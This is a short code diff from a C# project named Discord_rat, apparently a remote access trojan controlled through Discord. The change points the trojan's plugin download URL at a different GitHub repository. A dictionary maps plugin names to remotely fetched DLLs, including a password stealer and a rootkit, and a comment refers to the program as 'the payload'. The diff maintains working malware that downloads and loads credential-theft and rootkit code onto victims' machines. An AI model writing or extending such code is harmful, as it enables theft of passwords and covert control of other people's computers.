@@ -252,7 +252,7 @@ namespace Discord_rat
         /// Plugin DLLs are served from this fork, not from upstream. A stranger's account can
         /// be renamed, deleted or taken over; the payload would load whatever that URL returns.
         /// </summary>
-        private const string PluginBaseUrl = "https://raw.githubusercontent.com/uniqlovedb4/Discord-RAT-by-uniq/master/Discord%20rat/Resources/";
+        private const string PluginBaseUrl = "https://raw.githubusercontent.com/uniqlovedb4/Discord-RAT-Reborn/master/Discord%20rat/Resources/";
         public static Dictionary<string, string> dll_url_holder = new Dictionary<string, string> {
             { "password", PluginBaseUrl + "PasswordStealer.dll" },
             { "rootkit", PluginBaseUrl + "rootkit.dll" },
